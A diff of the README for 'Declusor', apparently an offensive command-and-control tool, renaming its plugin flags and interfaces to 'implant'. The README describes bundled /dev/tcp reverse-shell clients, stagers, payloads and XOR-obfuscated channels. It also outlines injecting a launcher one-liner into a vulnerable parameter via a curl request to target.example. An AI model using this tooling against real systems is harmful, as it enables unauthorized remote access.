@@ -82,10 +82,10 @@ Start Declusor by specifying your local listening IP and port:
 declusor 127.0.0.1 4444
 
 # Select the cross-platform Python client
-declusor 127.0.0.1 4444 --plugin py_socket
+declusor 127.0.0.1 4444 --implant py_socket
 
 # Load external custom plugins from an operator directory
-declusor 127.0.0.1 4444 --plugin-dir ~/custom_plugins --plugin my_agent
+declusor 127.0.0.1 4444 --implant-dir ~/custom_plugins --implant my_agent
 ```
 
 On startup, Declusor initializes the listener and **prints the exact one-liner launcher command** to run on your target.
@@ -174,7 +174,7 @@ Content-Type: application/json
 **1. Start Declusor locally on your interface (e.g. copying launcher to clipboard)**
 
 ```bash
-declusor 127.0.0.1 4444 --plugin shell_socket -O clipboard
+declusor 127.0.0.1 4444 --implant shell_socket -O clipboard
 ```
 
 **2. Inject the ~85-character one-liner directly into the vulnerable parameter**
@@ -211,10 +211,10 @@ curl -s -X POST https://target.example/api/diagnostics/ping \
 
 - **Decoupled Transport Abstraction (`ITransport`)**: Separates low-level byte streaming from session protocols. Native support for physical TCP sockets (`SocketTransport`, `TcpListener`), in-memory streams (`MemoryTransport`), and composable stream cipher decorators (`XorTransport`).
 - **Stream Fragmentation Immunity**: Egress and ingress cursors are tracked independently across stream decorators, guaranteeing that arbitrary TCP packet segmentation never desynchronizes obfuscated or encrypted channels.
-- **Three-Tier Dynamic Plugin Discovery**: Discovers transport plugins across repository built-ins, installed distribution packages (PEP 621 entry points), and drop-in operator directories (`--plugin-dir`).
+- **Three-Tier Dynamic Plugin Discovery**: Discovers transport plugins across repository built-ins, installed distribution packages (PEP 621 entry points), and drop-in operator directories (`--implant-dir`).
 - **Decoupled Transport Protocols & Agents**: Bundles native Linux `/dev/tcp` (`shell_socket`) and in-memory Python (`py_socket`) clients with zero hardcoded dependencies on the core orchestration engine.
-- **Contract-First Interface Isolation**: Enforces strict domain contracts (`IPluginExtension`, `IPluginRuntime`, `IConnection`, `ITransport`) with isolated asset overlays for launchers, initialization libraries, and payloads.
-- **Deterministic Conformance Test Suite**: Equips plugin authors with `PluginConformanceTestSuite` and typed test doubles (`MemoryTransport`, `DummyTransport`) to verify full contract compliance in milliseconds without brittle mocks or network port binding.
+- **Contract-First Interface Isolation**: Enforces strict domain contracts (`IImplantExtension`, `IImplantRuntime`, `IConnection`, `ITransport`) with isolated asset overlays for launchers, initialization libraries, and payloads.
+- **Deterministic Conformance Test Suite**: Equips plugin authors with `ImplantConformanceTestSuite` and typed test doubles (`MemoryTransport`, `DummyTransport`) to verify full contract compliance in milliseconds without brittle mocks or network port binding.
 
 ## Getting Started
 
@@ -260,30 +260,30 @@ declusor 127.0.0.1 4444
 Declusor was architected from day one as an extensible engine. Transport plugins are fully autonomous packages with their own manifests, assets, and tests:
 
 ```text
-plugins/<plugin_name>/
+implants/<implant_name>/
 ├── pyproject.toml                # Standalone package metadata & entry-point declaration
 ├── README.md                     # Documentation (## Modules and ## Design Principles)
 ├── src/declusor_<plugin_name>/   # Core transport and runtime implementation
 │   ├── __init__.py               # Public exports (__all__ = ["<PluginClass>"])
-│   ├── plugin.py                 # Implements IPluginExtension, IPluginRuntime, and IPluginProcessor
+│   ├── implant.py                 # Implements IImplantExtension, IImplantRuntime, and IImplantProcessor
 │   └── connection.py             # Implements IConnection and IOperationRenderer
 ├── assets/                       # Bundled stagers and operational payloads
 │   ├── launchers/                # Client bootstrap templates (e.g. client.sh, client.py)
 │   ├── libraries/                # In-memory initialization libraries (sent during handshake)
 │   └── modules/                  # On-demand capability modules organized by category
 └── tests/                        # Dedicated unit & contract conformance test suite
-    └── test_conformance.py       # Inherits from PluginConformanceTestSuite
+    └── test_conformance.py       # Inherits from ImplantConformanceTestSuite
 ```
 
 ### Multi-Tier Dynamic Discovery
 
 Declusor discovers plugins at runtime across three distinct source tiers with zero hardcoded coupling:
 
-1. **Built-in Plugins**: Shipped repository packages located in `plugins/`.
-2. **Python Entry Points**: Standard distribution packages registered via PEP 621 entry points (`[project.entry-points."declusor.plugins"]`).
-3. **Operator Drop-in Folders**: Custom plugin directories loaded dynamically on the fly via `--plugin-dir <path>`.
+1. **Built-in Plugins**: Shipped repository packages located in `implants/`.
+2. **Python Entry Points**: Standard distribution packages registered via PEP 621 entry points (`[project.entry-points."declusor.implants"]` and `[project.entry-points."declusor.transports"]`).
+3. **Operator Drop-in Folders**: Custom implant and transport directories loaded dynamically on the fly via `--implant-dir <path>` and `--transport-dir <path>`.
 
-For complete packaging tutorials, asset overlay mechanics, and step-by-step guides, check out the [Plugins Developer Guide](plugins/README.md).
+For complete packaging tutorials, asset overlay mechanics, and step-by-step guides, check out the [Plugins Developer Guide](implants/README.md).
 
 ## Architectural Highlights
 
